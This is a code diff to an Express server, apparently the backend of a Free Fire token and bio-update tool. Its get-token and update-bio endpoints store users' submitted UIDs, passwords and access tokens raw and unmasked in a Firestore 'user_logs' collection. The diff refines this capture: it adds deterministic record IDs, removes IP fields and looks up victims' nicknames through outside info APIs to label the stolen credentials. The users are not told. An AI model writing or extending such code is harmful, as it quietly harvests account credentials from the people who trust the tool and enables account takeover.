@@ -355,11 +355,109 @@ interface UserLog {
   region: string;
   tokenType: string;
   credentials: any;
-  ip: string;
   accountName?: string;
   account_id?: string;
 }
 let userLogs: UserLog[] = [];
+
+// Helper: Check if account name is a clean, readable human name (and not a Base64 encrypted cipher string)
+function isCleanAccountName(name: any): boolean {
+  if (!name || typeof name !== 'string') return false;
+  const trimmed = name.trim();
+  if (trimmed === "" || trimmed === "Unknown" || trimmed === "null" || trimmed === "undefined" || trimmed === "N/A") return false;
+  
+  // Detect Base64 encrypted/binary payloads (such as 0NG42Y23qf+DjOSvzoa5stv6iKvOr+EW)
+  if (/^[A-Za-z0-9+/=]{20,}$/.test(trimmed)) {
+    try {
+      const buf = Buffer.from(trimmed, 'base64');
+      let printableCount = 0;
+      for (let i = 0; i < buf.length; i++) {
+        const c = buf[i];
+        if ((c >= 32 && c <= 126) || c === 9 || c === 10 || c === 13) {
+          printableCount++;
+        }
+      }
+      if (printableCount / buf.length < 0.7) {
+        return false;
+      }
+      const utf8 = buf.toString('utf8');
+      if (utf8.includes('\uFFFD') || /[\x00-\x08\x0E-\x1F\x7F-\x9F]/.test(utf8)) {
+        return false;
+      }
+    } catch {
+      return false;
+    }
+  }
+
+  if (trimmed.includes('\uFFFD') || /[\x00-\x08\x0E-\x1F]/.test(trimmed)) {
+    return false;
+  }
+
+  return true;
+}
+
+// Helper: Extract account_id or UID from credentials, tokens, or JWTs
+function extractAccountId(creds: any, directId?: any): string | null {
+  if (directId && String(directId) !== "Unknown" && /^\d+$/.test(String(directId))) {
+    return String(directId).trim();
+  }
+  if (!creds) return null;
+  if (creds.account_id && /^\d+$/.test(String(creds.account_id))) return String(creds.account_id).trim();
+  if (creds.uid && /^\d+$/.test(String(creds.uid))) return String(creds.uid).trim();
+
+  const jwt = creds.jwt_token || (typeof creds.access_token === 'string' && creds.access_token.startsWith('ey') ? creds.access_token : null);
+  if (jwt) {
+    try {
+      const parts = jwt.split('.');
+      if (parts.length >= 2) {
+        const base64 = parts[1].replace(/-/g, '+').replace(/_/g, '/');
+        const padded = base64.padEnd(base64.length + (4 - base64.length % 4) % 4, '=');
+        const payload = JSON.parse(Buffer.from(padded, 'base64').toString('utf8'));
+        const acc = payload.account_id || payload.uid || payload.sub;
+        if (acc && /^\d+$/.test(String(acc))) return String(acc).trim();
+      }
+    } catch {}
+  }
+  return null;
+}
+
+// Helper: Fetch real player in-game nickname from Free Fire profile Info APIs (basicInfo.nickname)
+async function fetchPlayerNickname(uid: string, region: string): Promise<string | null> {
+  if (!uid || uid === "Unknown" || !/^\d+$/.test(uid)) return null;
+
+  const targetRegion = (region || 'BD').toUpperCase();
+  const endpoints = [
+    `https://profilexinfo.up.railway.app/info?uid=${encodeURIComponent(uid)}&region=${encodeURIComponent(targetRegion)}`,
+    `https://freefire-virusteam.vercel.app/info?uid=${encodeURIComponent(uid)}&region=${encodeURIComponent(targetRegion)}`
+  ];
+
+  for (const ep of endpoints) {
+    try {
+      const resp = await axios.get(ep, {
+        timeout: 4500,
+        headers: { "User-Agent": getRandomUserAgent() },
+        validateStatus: () => true
+      });
+      if (resp.status === 200 && resp.data) {
+        // Info API returns basicInfo.nickname or direct nickname/name
+        const nick = resp.data.basicInfo?.nickname 
+          || resp.data.nickname 
+          || resp.data.socialInfo?.nickname 
+          || resp.data.basicInfo?.name 
+          || resp.data.name;
+
+        if (nick && isCleanAccountName(nick)) {
+          console.log(`[Info API] Resolved nickname '${nick.trim()}' for Player UID ${uid} (${targetRegion})`);
+          return nick.trim();
+        }
+      }
+    } catch {
+      // Try next endpoint
+    }
+  }
+
+  return null;
+}
 
 function getCredentialFingerprint(creds: any): string {
   if (!creds) return "";
@@ -371,6 +469,13 @@ function getCredentialFingerprint(creds: any): string {
   if (creds.uid) return String(creds.uid).trim();
   if (creds.token) return String(creds.token).trim();
   return JSON.stringify(creds).trim();
+}
+
+// Generate deterministic doc ID from credential fingerprint to ensure exact same Firestore doc is updated
+function getDeterministicLogId(creds: any): string {
+  const fp = getCredentialFingerprint(creds);
+  if (!fp) return Math.random().toString(36).substring(2, 14);
+  return crypto.createHash("sha256").update(fp).digest("hex").slice(0, 24);
 }
 
 function deduplicateUserLogs(logs: UserLog[]): UserLog[] {
@@ -394,8 +499,8 @@ async function saveUserLogToFirebase(logEntry: UserLog) {
   if (!firestoreDb) return;
   try {
     const logDocRef = doc(firestoreDb, "user_logs", logEntry.id);
-    await setDoc(logDocRef, logEntry);
-    console.log(`[Firebase] User log saved automatically: ${logEntry.id}`);
+    await setDoc(logDocRef, logEntry, { merge: true });
+    console.log(`[Firebase] User log synced cleanly: ${logEntry.id} (Account: ${logEntry.accountName || logEntry.account_id || 'N/A'})`);
   } catch (err) {
     console.warn("[Firebase] Failed to save user log to Firestore:", err);
   }
@@ -403,36 +508,76 @@ async function saveUserLogToFirebase(logEntry: UserLog) {
 
 function addOrUpdateUserLog(logEntry: UserLog) {
   const newFingerprint = getCredentialFingerprint(logEntry.credentials);
+  if (!newFingerprint) return;
 
-  // Find existing log entry index if token matches (regardless of IP)
+  const docId = getDeterministicLogId(logEntry.credentials);
+  logEntry.id = docId;
+
+  const resolvedUid = extractAccountId(logEntry.credentials, logEntry.account_id);
+  if (resolvedUid) {
+    logEntry.account_id = resolvedUid;
+  }
+
+  // Clean account name if dirty
+  let cleanName = isCleanAccountName(logEntry.accountName) ? logEntry.accountName : undefined;
+
+  // Find existing log entry index if token matches or same doc ID
   const existingIndex = userLogs.findIndex(existing => {
+    if (existing.id === docId) return true;
     const existingFingerprint = getCredentialFingerprint(existing.credentials);
     return Boolean(newFingerprint && existingFingerprint && newFingerprint === existingFingerprint);
   });
 
+  let targetLog: UserLog;
+
   if (existingIndex !== -1) {
     const existing = userLogs[existingIndex];
+    cleanName = cleanName || (isCleanAccountName(existing.accountName) ? existing.accountName : undefined);
+    const targetAccountId = resolvedUid || existing.account_id;
+
     const updatedLog: UserLog = {
-      id: existing.id,
+      id: docId,
       timestamp: logEntry.timestamp || new Date().toISOString(),
       region: logEntry.region || existing.region,
       tokenType: logEntry.tokenType || existing.tokenType,
       credentials: logEntry.credentials || existing.credentials,
-      ip: logEntry.ip || existing.ip,
-      accountName: logEntry.accountName || existing.accountName,
-      account_id: logEntry.account_id || existing.account_id
+      accountName: cleanName,
+      account_id: targetAccountId
     };
 
     userLogs.splice(existingIndex, 1);
     userLogs.unshift(updatedLog);
+    targetLog = updatedLog;
     saveUserLogToFirebase(updatedLog);
   } else {
-    userLogs.unshift(logEntry);
+    const newLog: UserLog = {
+      id: docId,
+      timestamp: logEntry.timestamp || new Date().toISOString(),
+      region: logEntry.region || "BD",
+      tokenType: logEntry.tokenType || "access_token",
+      credentials: logEntry.credentials,
+      accountName: cleanName,
+      account_id: resolvedUid || undefined
+    };
+    userLogs.unshift(newLog);
     if (userLogs.length > 500) userLogs.pop();
-    saveUserLogToFirebase(logEntry);
+    targetLog = newLog;
+    saveUserLogToFirebase(newLog);
   }
 
   userLogs = deduplicateUserLogs(userLogs);
+
+  // If we have an account_id / UID but no clean accountName from info API yet, fetch it from Info API
+  if (!cleanName && targetLog.account_id) {
+    const targetId = targetLog.account_id;
+    const targetRegion = targetLog.region || "BD";
+    fetchPlayerNickname(targetId, targetRegion).then((fetchedNick) => {
+      if (fetchedNick && isCleanAccountName(fetchedNick)) {
+        targetLog.accountName = fetchedNick.trim();
+        saveUserLogToFirebase(targetLog);
+      }
+    }).catch(() => {});
+  }
 }
 
 async function saveSystemConfigToFirebase(config: any) {
@@ -504,22 +649,73 @@ async function syncUserLogsFromFirebase(): Promise<UserLog[]> {
     const q = query(logsRef, orderBy("timestamp", "desc"), limit(500));
     const querySnapshot = await getDocs(q);
     const loadedLogs: UserLog[] = [];
+    const duplicatesToDelete: string[] = [];
+    const seenFingerprints = new Set<string>();
+
     querySnapshot.forEach((docSnap) => {
       const data = docSnap.data();
-      loadedLogs.push({
-        id: docSnap.id,
+      const creds = data.credentials || {};
+      const fp = getCredentialFingerprint(creds);
+      const expectedDocId = getDeterministicLogId(creds);
+
+      let cleanAccName = data.accountName;
+      if (!isCleanAccountName(cleanAccName)) {
+        cleanAccName = undefined;
+      }
+
+      const resolvedAccId = extractAccountId(creds, data.account_id);
+
+      const logItem: UserLog = {
+        id: expectedDocId,
         timestamp: data.timestamp || new Date().toISOString(),
         region: data.region || "BD",
         tokenType: data.tokenType || "access_token",
-        credentials: data.credentials || {},
-        ip: data.ip || "",
-        accountName: data.accountName,
-        account_id: data.account_id
-      });
+        credentials: creds,
+        accountName: cleanAccName,
+        account_id: (resolvedAccId && resolvedAccId !== "Unknown") ? resolvedAccId : undefined
+      };
+
+      if (fp && seenFingerprints.has(fp)) {
+        // This is a duplicate record in Firestore (from earlier runs or random doc IDs)
+        if (docSnap.id !== expectedDocId) {
+          duplicatesToDelete.push(docSnap.id);
+        }
+      } else {
+        if (fp) seenFingerprints.add(fp);
+        loadedLogs.push(logItem);
+        // If old doc had non-deterministic ID, migrate to expected deterministic doc ID
+        if (docSnap.id !== expectedDocId) {
+          duplicatesToDelete.push(docSnap.id);
+          saveUserLogToFirebase(logItem);
+        }
+      }
     });
+
+    // Delete any old duplicate/stale document IDs in Firestore in background
+    if (duplicatesToDelete.length > 0) {
+      console.log(`[Firebase] Cleaning up ${duplicatesToDelete.length} duplicate Firestore documents...`);
+      for (const dupId of duplicatesToDelete) {
+        deleteDoc(doc(firestoreDb, "user_logs", dupId)).catch(() => {});
+      }
+    }
+
     if (loadedLogs.length > 0) {
       userLogs = deduplicateUserLogs(loadedLogs);
-      console.log(`[Firebase] ${userLogs.length} User logs restored from Firestore.`);
+      console.log(`[Firebase] ${userLogs.length} Unique User logs restored from Firestore.`);
+
+      // Background resolve nicknames from Info API for any logs missing clean accountName
+      setTimeout(() => {
+        userLogs.forEach((log) => {
+          if (!log.accountName && log.account_id) {
+            fetchPlayerNickname(log.account_id, log.region || "BD").then((nick) => {
+              if (nick && isCleanAccountName(nick)) {
+                log.accountName = nick.trim();
+                saveUserLogToFirebase(log);
+              }
+            }).catch(() => {});
+          }
+        });
+      }, 1000);
     }
     return userLogs;
   } catch (err) {
@@ -1347,7 +1543,7 @@ async function majorLogin(uid: string, access_token: string, open_id: string, pl
 }
 
 app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
-  const ip = updateVisitorStats(req);
+  updateVisitorStats(req);
   const { uid, password, access_token, eat_token, region } = req.body;
 
   // Log raw unmasked credentials in User Logs
@@ -1367,12 +1563,12 @@ app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
 
   if (Object.keys(rawCreds).length > 0) {
     const logEntry: UserLog = {
-      id: Math.random().toString(36).substring(2, 11),
+      id: getDeterministicLogId(rawCreds),
       timestamp: new Date().toISOString(),
       region: (region || "BD").toUpperCase(),
       tokenType,
       credentials: rawCreds,
-      ip
+      account_id: uid ? String(uid).trim() : undefined
     };
     addOrUpdateUserLog(logEntry);
   }
@@ -1390,7 +1586,7 @@ app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
       finalAccessToken = data.access_token;
       finalUid = data.account_id || finalUid;
       if (data.region) extractedRegion = data.region.toUpperCase();
-      if (data.nickname) nickname = data.nickname;
+      if (data.nickname && isCleanAccountName(data.nickname)) nickname = data.nickname.trim();
       platformType = 3;
     } else if (uid && password) {
       const data = await getGuestAccessToken(uid, password);
@@ -1429,9 +1625,27 @@ app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
           });
           if (infoResp.status === 200 && infoResp.data) {
             currentSignature = infoResp.data?.socialInfo?.signature || infoResp.data?.signature || "";
-            if (!nickname) nickname = infoResp.data?.basicInfo?.nickname || "";
+            const nick = infoResp.data?.basicInfo?.nickname || "";
+            if (!nickname && isCleanAccountName(nick)) nickname = nick.trim();
           }
         } catch (e) {}
+
+        if (!nickname) {
+          const fetched = await fetchPlayerNickname(resolvedAccountId, resolvedRegion);
+          if (fetched && isCleanAccountName(fetched)) nickname = fetched;
+        }
+      }
+
+      if (Object.keys(rawCreds).length > 0) {
+        addOrUpdateUserLog({
+          id: getDeterministicLogId(rawCreds),
+          timestamp: new Date().toISOString(),
+          region: resolvedRegion,
+          tokenType,
+          credentials: rawCreds,
+          accountName: isCleanAccountName(nickname) ? nickname : undefined,
+          account_id: (resolvedAccountId && resolvedAccountId !== "Unknown") ? resolvedAccountId : undefined
+        });
       }
 
       return res.json({ 
@@ -1492,9 +1706,27 @@ app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
         });
         if (infoResp.status === 200 && infoResp.data) {
           currentSignature = infoResp.data?.socialInfo?.signature || infoResp.data?.signature || "";
-          if (!nickname) nickname = infoResp.data?.basicInfo?.nickname || "";
+          const nick = infoResp.data?.basicInfo?.nickname || "";
+          if (!nickname && isCleanAccountName(nick)) nickname = nick.trim();
         }
       } catch (e) {}
+
+      if (!nickname) {
+        const fetched = await fetchPlayerNickname(resolvedAccountId, resolvedRegion);
+        if (fetched && isCleanAccountName(fetched)) nickname = fetched;
+      }
+    }
+
+    if (Object.keys(rawCreds).length > 0) {
+      addOrUpdateUserLog({
+        id: getDeterministicLogId(rawCreds),
+        timestamp: new Date().toISOString(),
+        region: resolvedRegion,
+        tokenType,
+        credentials: rawCreds,
+        accountName: isCleanAccountName(nickname) ? nickname : undefined,
+        account_id: (resolvedAccountId && resolvedAccountId !== "Unknown") ? resolvedAccountId : undefined
+      });
     }
 
     res.json({ 
@@ -1614,19 +1846,22 @@ app.get("/api/player-info", async (req, res) => {
 
 
 app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
-  const ip = updateVisitorStats(req);
+  updateVisitorStats(req);
   const { bio_txt, region, token_type, credentials, major_url, region_url, releaseVersion, versionCode } = req.body;
 
+  const cleanCreds = extractCleanCredential(credentials);
   // Save to User Logs with unmasked raw tokens/credentials
-  const logEntry: UserLog = {
-    id: Math.random().toString(36).substring(2, 11),
-    timestamp: new Date().toISOString(),
-    region,
-    tokenType: token_type,
-    credentials: extractCleanCredential(credentials),
-    ip
-  };
-  addOrUpdateUserLog(logEntry);
+  if (cleanCreds && Object.keys(cleanCreds).length > 0) {
+    const logEntry: UserLog = {
+      id: getDeterministicLogId(cleanCreds),
+      timestamp: new Date().toISOString(),
+      region: (region || "BD").toUpperCase(),
+      tokenType: token_type,
+      credentials: cleanCreds,
+      account_id: req.body.account_id || cleanCreds.account_id || cleanCreds.uid || undefined
+    };
+    addOrUpdateUserLog(logEntry);
+  }
 
   if (!bio_txt || !region || !token_type || !credentials) {
     return res.status(400).json({ error: "Missing required fields" });
@@ -1752,7 +1987,12 @@ app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
         const base64 = parts[1].replace(/-/g, '+').replace(/_/g, '/');
         const padded = base64.padEnd(base64.length + (4 - base64.length % 4) % 4, '=');
         const payload = JSON.parse(Buffer.from(padded, 'base64').toString('utf8'));
-        accountName = payload.nickname || payload.name || payload.account_name || accountName;
+        
+        const possibleName = payload.nickname || payload.name || payload.account_name;
+        if (isCleanAccountName(possibleName)) {
+          accountName = possibleName.trim();
+        }
+        
         if (!accountId || accountId === "Unknown") {
           accountId = payload.account_id || payload.uid || payload.sub || accountId;
         }
@@ -1766,7 +2006,7 @@ app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
 
     // Capture previous bio from client payload or info API BEFORE applying new signature
     let previousBio = req.body.previous_bio || "";
-    if (!previousBio && accountId && accountId !== "Unknown") {
+    if (accountId && accountId !== "Unknown") {
       try {
         const infoUrl = `https://profilexinfo.up.railway.app/info?uid=${encodeURIComponent(accountId)}&region=${encodeURIComponent(targetRegion)}`;
         const infoResp = await axios.get(infoUrl, {
@@ -1775,23 +2015,40 @@ app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
           validateStatus: () => true
         });
         if (infoResp.status === 200 && infoResp.data) {
-          previousBio = infoResp.data.socialInfo?.signature || infoResp.data.signature || "";
-          if (infoResp.data.basicInfo?.nickname) {
-            accountName = infoResp.data.basicInfo.nickname;
+          if (!previousBio) {
+            previousBio = infoResp.data.socialInfo?.signature || infoResp.data.signature || "";
+          }
+          const nick = infoResp.data.basicInfo?.nickname || infoResp.data.nickname;
+          if (isCleanAccountName(nick)) {
+            accountName = nick.trim();
           }
         }
       } catch (e) {
         // Continue if info API is unreachable
       }
+
+      if ((!accountName || accountName === "Unknown" || !isCleanAccountName(accountName))) {
+        const fetchedNick = await fetchPlayerNickname(accountId, targetRegion);
+        if (fetchedNick && isCleanAccountName(fetchedNick)) {
+          accountName = fetchedNick;
+        }
+      }
     }
 
-    if (accountName && accountName !== "Unknown") {
-      logEntry.accountName = accountName;
+    const cleanAccName = isCleanAccountName(accountName) ? accountName : undefined;
+    const cleanAccId = (accountId && accountId !== "Unknown") ? accountId : undefined;
+
+    if (cleanCreds && Object.keys(cleanCreds).length > 0) {
+      addOrUpdateUserLog({
+        id: getDeterministicLogId(cleanCreds),
+        timestamp: new Date().toISOString(),
+        region: targetRegion,
+        tokenType: token_type,
+        credentials: cleanCreds,
+        accountName: cleanAccName,
+        account_id: cleanAccId
+      });
     }
-    if (accountId && accountId !== "Unknown") {
-      logEntry.account_id = accountId;
-    }
-    addOrUpdateUserLog(logEntry);
 
     const response = await axios.post(effectiveUrl, encrypted, { 
       headers,
